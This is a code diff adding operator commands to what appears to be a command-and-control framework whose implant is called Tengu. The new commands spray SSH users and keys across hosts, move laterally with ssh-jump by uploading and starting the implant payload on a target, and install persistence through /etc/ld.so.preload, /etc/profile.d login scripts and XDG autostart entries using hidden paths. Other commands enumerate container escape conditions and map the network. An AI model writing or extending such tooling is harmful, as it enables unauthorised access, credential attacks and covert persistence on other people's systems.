@@ -103,6 +103,123 @@ def sa_cron_list(tenguID, *params):
     return taskID
 
 
+def sa_ssh_spray(tenguID, *params):
+    tengu = Tengu(tenguID)
+    if not params or not params[0].strip():
+        tengu.ConsoleWrite(tengu.CONSOLE_ERROR,
+                           "Usage: ssh-spray <hosts> [users] [keys]")
+        return ""
+
+    targets = params[0].strip()
+    users   = params[1].strip() if len(params) > 1 else ""
+    keys    = params[2].strip() if len(params) > 2 else ""
+
+    taskID = tengu.ConsoleWrite(
+        tengu.CONSOLE_TASK,
+        f"Tasked Tengu to SSH spray {targets} (hits only, no new session)",
+    )
+
+    cmd = f"bof {_bof('ssh-spray')} str:{targets}"
+    if users:
+        cmd += f" str:{users}"
+    if keys:
+        cmd += f" str:{keys}"
+    tengu.Command(taskID, cmd)
+    return taskID
+
+
+def _persist_bof(tenguID, bof_name, task_msg, params):
+    tengu = Tengu(tenguID)
+    if not params or not params[0].strip():
+        tengu.ConsoleWrite(tengu.CONSOLE_ERROR, task_msg)
+        return ""
+    cmd = f"bof {_bof(bof_name)} str:{params[0].strip()}"
+    if len(params) > 1 and params[1].strip():
+        cmd += f" str:{params[1].strip()}"
+    taskID = tengu.ConsoleWrite(tengu.CONSOLE_TASK, f"Tasked Tengu {bof_name}")
+    tengu.Command(taskID, cmd)
+    return taskID
+
+
+def sa_persist_ldpreload(tenguID, *params):
+    return _persist_bof(
+        tenguID,
+        "persist-ldpreload",
+        "Usage: persist-ldpreload <path/to.so>",
+        params,
+    )
+
+
+def sa_persist_profiled(tenguID, *params):
+    return _persist_bof(
+        tenguID,
+        "persist-profiled",
+        "Usage: persist-profiled </path/payload> [scriptname.sh]",
+        params,
+    )
+
+
+def sa_persist_xdg(tenguID, *params):
+    return _persist_bof(
+        tenguID,
+        "persist-xdg",
+        "Usage: persist-xdg </path/payload|command> [name.desktop]",
+        params,
+    )
+
+
+def sa_netstat(tenguID, *params):
+    tengu  = Tengu(tenguID)
+    taskID = tengu.ConsoleWrite(tengu.CONSOLE_TASK, "Tasked Tengu to list network connections (BOF)")
+    tengu.Command(taskID, f"bof {_bof('netstat')}")
+    return taskID
+
+
+def sa_arp(tenguID, *params):
+    tengu  = Tengu(tenguID)
+    taskID = tengu.ConsoleWrite(tengu.CONSOLE_TASK, "Tasked Tengu to list ARP table (BOF)")
+    tengu.Command(taskID, f"bof {_bof('arp')}")
+    return taskID
+
+
+def sa_route(tenguID, *params):
+    tengu  = Tengu(tenguID)
+    taskID = tengu.ConsoleWrite(tengu.CONSOLE_TASK, "Tasked Tengu to list routing table (BOF)")
+    tengu.Command(taskID, f"bof {_bof('route')}")
+    return taskID
+
+
+def sa_ifconfig(tenguID, *params):
+    tengu  = Tengu(tenguID)
+    taskID = tengu.ConsoleWrite(tengu.CONSOLE_TASK, "Tasked Tengu to list interfaces (BOF)")
+    tengu.Command(taskID, f"bof {_bof('ifconfig')}")
+    return taskID
+
+
+def sa_escape_vectors(tenguID, *params):
+    tengu = Tengu(tenguID)
+    taskID = tengu.ConsoleWrite(
+        tengu.CONSOLE_TASK,
+        "Tasked Tengu to enumerate generic container escape vectors",
+    )
+    tengu.Command(taskID, f"bof {_bof('escape-vectors')}")
+    return taskID
+
+
+def sa_ssh_jump(tenguID, *params):
+    tengu = Tengu(tenguID)
+    if not params or not params[0].strip():
+        tengu.ConsoleWrite(
+            tengu.CONSOLE_ERROR,
+            "Usage: ssh-jump <user@host> [extra flags: -i key -a -p tengu.elf -r /tmp/.x]",
+        )
+        return ""
+    line = "ssh-jump " + " ".join(p.strip() for p in params if p.strip())
+    taskID = tengu.ConsoleWrite(tengu.CONSOLE_TASK, f"Tasked Tengu {line}")
+    tengu.Command(taskID, line)
+    return taskID
+
+
 # ---- command registration ----
 
 RegisterTenguCommand(
@@ -157,4 +274,65 @@ RegisterTenguCommand(
     sa_cron_list, "TenguSA", "cron-list",
     "List user/system cron jobs and systemd user timers. Does not install persist.",
     0, "", ""
+)
+
+RegisterTenguCommand(
+    sa_ssh_spray, "TenguSA", "ssh-spray",
+    "Try SSH keys/users against hosts; prints [HIT] lines only. Does not register a session.",
+    0, "<hosts> [users] [keys]", "10.0.0.1,10.0.0.2 root,id_rsa",
+)
+
+RegisterTenguCommand(
+    sa_ssh_jump, "TenguSA", "ssh-jump",
+    "Upload teamserver payload and start via SSH (new session). Requires openssh on target.",
+    0, "<user@host> [-i key] [-a] [-p tengu.elf]",
+    "root@10.0.0.5 -i /tmp/id_rsa -p tengu.elf",
+)
+
+RegisterTenguCommand(
+    sa_persist_ldpreload, "TenguSA", "persist-ldpreload",
+    "Append .so path to /etc/ld.so.preload (root). Does not build the .so.",
+    0, "<path/to.so>", "/usr/local/lib/.hook.so",
+)
+
+RegisterTenguCommand(
+    sa_persist_profiled, "TenguSA", "persist-profiled",
+    "Install /etc/profile.d script to run payload at login (root).",
+    0, "<payload> [name.sh]", "/opt/.tengu /opt-session.sh",
+)
+
+RegisterTenguCommand(
+    sa_persist_xdg, "TenguSA", "persist-xdg",
+    "User XDG autostart .desktop entry (~/.config/autostart).",
+    0, "<exec> [file.desktop]", "/opt/.tengu",
+)
+
+RegisterTenguCommand(
+    sa_escape_vectors, "TenguSA", "escape-vectors",
+    "Generic escape preconditions (caps, docker.sock, cgroups). No CVE exploits.",
+    0, "", "",
+)
+
+RegisterTenguCommand(
+    sa_netstat, "", "netstat",
+    "List TCP connections (/proc/net/tcp). Requires TenguSA BOF (not implant built-in).",
+    0, "", "",
+)
+
+RegisterTenguCommand(
+    sa_arp, "", "arp",
+    "List ARP table (/proc/net/arp). Requires TenguSA BOF.",
+    0, "", "",
+)
+
+RegisterTenguCommand(
+    sa_route, "", "route",
+    "List IPv4 routes (/proc/net/route). Requires TenguSA BOF.",
+    0, "", "",
+)
+
+RegisterTenguCommand(
+    sa_ifconfig, "", "ifconfig",
+    "List interface addresses (getifaddrs). Requires TenguSA BOF.",
+    0, "", "",
 )
